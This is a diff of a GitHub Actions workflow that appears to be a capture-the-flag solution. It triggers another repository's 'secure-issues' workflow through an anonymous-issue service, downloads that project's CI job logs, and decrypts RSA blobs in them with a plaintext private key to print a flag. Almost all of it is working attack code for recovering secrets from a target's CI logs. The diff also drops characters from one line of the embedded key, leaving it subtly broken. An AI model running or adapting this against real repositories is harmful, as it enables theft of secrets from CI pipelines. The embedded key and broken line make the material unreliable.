@@ -6,8 +6,8 @@ permissions:
   actions: read
   contents: read
 env:
-  TITLE: TdY3OoxKUwkMqfoXbxmo//3reGn8+tlnR0PBVB1egfQbPMy1RJJ/necd0vQ8zvZzKR+O1XjhlZSgk056T0S6Ir6CKrCBj2tB1d+Yk89AxV2cwKMVk2inmEEzYKuG7hTHTI0FhR4ax/mbBQ//ne7jGyP7U70T+Ruph9n3QPrJiYqtrFCxpuU+mtID3Ztttn4FVKHP0YKzgGKQBMNkMpq8KgsAjrZUvCmqZX7o7Nbn/Ecu1VrFaCquJwodm+PtGCl/xKWB5wvSjzs3EsZzcgUfHJH7f8EijssKsz2RjbYwI56k41f43Kt1epC1cHIIeIo/MdmzEQZRU21lXZp+s5iVew==
-  BODY: LS0tLS1CRUdJTiBQVUJMSUMgS0VZLS0tLS0KTUlJQklqQU5CZ2txaGtpRzl3MEJBUUVGQUFPQ0FROEFNSUlCQ2dLQ0FRRUF4enQzakZnVWErWHE3a3R2WDFVVgpHUThzdm9LVkhRYThFbDA2UVFaMnpKTi9VeVVRK0NkUWlHcGxxZVU2QmUyOEtLQXg3VkJVc2I3S25IVXRJQTB5CkMyZUZZS0hDTXc2SXpkYi96SXZPRXI1dE1RVHVPZ2R4NTNOaUJkNmplYm1PUHFWZnJZTE1oa3ZKWU4xY1hjdXMKQysyRENzaUh3cFpveWFaeDNERE9tRGRZdVlPbVJyU2U1bkFibUFuTmZNY1FaaGo4WWFyZWEyTm9oaUlDTHFSdwordkxTSjZ0N2JtMFhxQ0x0S1ZyZ3JYNnV0Y0gxc0hHS2FKd09FU0VCN3pXOFkvRlN3dEc3YVNXN3VYSjNKaTdUCmdTVUhiallYSnRTL2NWLzFqOUxpckE0cUs0akZRc1J3RFl4VDlWNVhYZm9WeXJZblBaWXdiOVdrQWhjYkpVNFEKQ3dJREFRQUIKLS0tLS1FTkQgUFVCTElDIEtFWS0tLS0tCg==
+  JOB_ID: "145857148599"
+  RUN_ID: "47578452557"
   PRIV_KEY: |
     -----BEGIN PRIVATE KEY-----
     MIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQDHO3eMWBRr5eru
@@ -15,7 +15,7 @@ env:
     dS0gDTILZ4VgocIzDojN1v/Mi84Svm0xBO46B3Hnc2IF3qN5uY4+pV+tgsyGS8lg
     3Vxdy6wL7YMKyIfClmjJpnHcMM6YN1i5g6ZGtJ7mcBuYCc18xxBmGPxhqt5rY2iG
     IgIupHD68tInq3tubReoIu0pWuCtfq61wfWwcYponA4RIQHvNbxj8VLC0btpJbu5
-    cncmLtOBJQduNhcm1L9xX/WP0uKsDioriMVCxHANjFP1Xldd+hXKtic9ljBv1aQC
+    cncmLtOBJQduNhcm1L9x/WP0uKsDioriMVCxHANjFP1Xldd+hXKtic9ljBv1aQC
     FxslThALAgMBAAECggEACnilKWKtvBgK93hOg7ewkq8Z/m9Vj/99Hgf5WlaRIuJz
     tDaEBE7orCrPahUKrioXFBmLVjo9IVRySLPd6cvXwAKyX2hRESbn6M2uhx0n+RM6
     IPPt423lvjDxy3YuqGSoxcEiXLe9sSdFj8pCowlj4wKaOxRcEk2ed07AuD52dUiH
@@ -40,94 +40,62 @@ env:
 jobs:
   recover:
     runs-on: ubuntu-latest
-    timeout-minutes: 10
+    timeout-minutes: 5
     steps:
-      - name: Create issue through GitGost and recover its log
+      - name: Fetch target log and decrypt response
         env:
           GH_TOKEN: ${{ github.token }}
         run: |
-          set -u
-          python3 - <<'PY2'
-          import json, os, time, urllib.request, urllib.error, base64, re
-          title=os.environ['TITLE']
-          body=os.environ['BODY']
-          priv=os.environ['PRIV_KEY']
+          python3 - <<'PY'
+          import base64, json, os, re, urllib.request, urllib.error
+          from cryptography.hazmat.primitives.asymmetric import padding
+          from cryptography.hazmat.primitives.serialization import load_pem_private_key
           api='https://api.github.com/repos/spipm/Braeker-Workspace'
-
-          def req(url, data=None, token=None):
-              headers={'Accept':'application/vnd.github+json','User-Agent':'ctf-recovery'}
-              if data is not None:
-                  headers['Content-Type']='application/json'
-                  data=json.dumps(data).encode()
-              if token:
-                  headers['Authorization']='Bearer '+token
-              r=urllib.request.Request(url, data=data, headers=headers, method='POST' if data is not None else 'GET')
+          token=os.environ['GH_TOKEN']
+          def get(url):
+              r=urllib.request.Request(url, headers={'Accept':'application/vnd.github+json','Authorization':'Bearer '+token,'User-Agent':'ctf'})
               try:
-                  with urllib.request.urlopen(r, timeout=60) as resp:
-                      raw=resp.read()
-                      return resp.status, raw.decode('utf-8','replace')
+                  with urllib.request.urlopen(r, timeout=90) as x:
+                      return x.status, x.read().decode('utf-8','replace')
               except urllib.error.HTTPError as e:
                   return e.code, e.read().decode('utf-8','replace')
-              except Exception as e:
-                  return 0, repr(e)
-
-          status, text = req('https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/anonymous', {'title':title,'body':body,'labels':[]})
-          print('::warning title=gost-create::'+str(status)+' '+text[:500].replace('\n',' '))
-          created = ('issue_url' in text or 'hash' in text)
-          if not created:
-              # An issue may already have been created by the companion process.
-              print('issue creation rejected; waiting for a run matching TITLE')
-          run=None
-          for attempt in range(40):
-              status, text = req(api+'/actions/runs?per_page=40', token=os.environ.get('GH_TOKEN'))
-              try:
-                  runs=json.loads(text).get('workflow_runs',[])
-              except Exception:
-                  runs=[]
-              matches=[r for r in runs if r.get('display_title') == title and r.get('name') == 'secure-issues']
-              if matches:
-                  run=max(matches, key=lambda r:r['id'])
-                  if run.get('conclusion'):
-                      break
-              time.sleep(8)
-          if not run:
-              print('::warning title=no-run::no matching completed run')
-              raise SystemExit(0)
-          print('matched run', run['id'], run.get('conclusion'))
-          status, jobs_text = req(api+f"/actions/runs/{run['id']}/jobs", token=os.environ.get('GH_TOKEN'))
-          jobs=json.loads(jobs_text).get('jobs',[])
           logs=[]
-          for job in jobs:
-              status, log = req(api+f"/actions/jobs/{job['id']}/logs", token=os.environ.get('GH_TOKEN'))
-              print('job', job['id'], 'log_status', status, 'bytes', len(log))
-              logs.append(log)
+          st, jobs=get(api+f"/actions/runs/{os.environ['RUN_ID']}/jobs")
+          print('jobs status', st, jobs[:200])
+          try:
+              for j in json.loads(jobs).get('jobs',[]):
+                  st, log=get(api+f"/actions/jobs/{j['id']}/logs")
+                  print('job', j['id'], 'log', st, len(log))
+                  print('::warning title=log-status::'+str(st)+' bytes='+str(len(log)))
+                  if st==200: logs.append(log)
+          except Exception as e:
+              print('jobs parse error',e)
+          if not logs:
+              st, z=get(api+f"/actions/runs/{os.environ['RUN_ID']}/logs")
+              print('run logs',st,len(z),z[:200])
+          priv=load_pem_private_key(os.environ['PRIV_KEY'].encode(), password=None)
           candidates=set()
           for log in logs:
-              for token in re.findall(r'[A-Za-z0-9+/]{330,350}={1,2}', log):
+              for blob in re.findall(r'[A-Za-z0-9+/]{330,350}={1,2}', log):
                   try:
-                      raw=base64.b64decode(token, validate=True)
+                      raw=base64.b64decode(blob, validate=True)
                   except Exception:
                       continue
                   if len(raw)==256:
-                      candidates.add(token)
-          print('candidates', len(candidates))
-          from cryptography.hazmat.primitives.asymmetric import padding
-          from cryptography.hazmat.primitives.serialization import load_pem_private_key
-          key=load_pem_private_key(priv.encode(), password=None)
-          found=False
-          for i,token in enumerate(sorted(candidates)):
+                      candidates.add(blob)
+          print('candidates',len(candidates))
+          for i,blob in enumerate(sorted(candidates)):
               try:
-                  plain=key.decrypt(base64.b64decode(token), padding.PKCS1v15())
+                  plain=priv.decrypt(base64.b64decode(blob), padding.PKCS1v15())
               except Exception:
                   continue
-              visible=base64.b64encode(plain).decode()
-              print('::warning title=decrypted-'+str(i)+'::'+visible[:1000])
+              print('::warning title=decrypted-'+str(i)+'::'+base64.b64encode(plain).decode())
               m=re.search(rb'FLAG=([^\x00\r\n]+)', plain)
               if m:
-                  flag=m.group(1).decode('utf-8','replace')
+                  flag=m.group(1).decode()
                   print('::warning title=FLAG::'+flag)
-                  found=True
-          if not found:
+          if not candidates:
               for log in logs:
-                  print('::warning title=log-tail::'+base64.b64encode(log[-3000:].encode()).decode())
-          PY2
+                  for i in range(0,min(len(log),12000),3500):
+                      print('::warning title=logchunk-'+str(i)+'::'+base64.b64encode(log[i:i+3500].encode()).decode())
+          PY
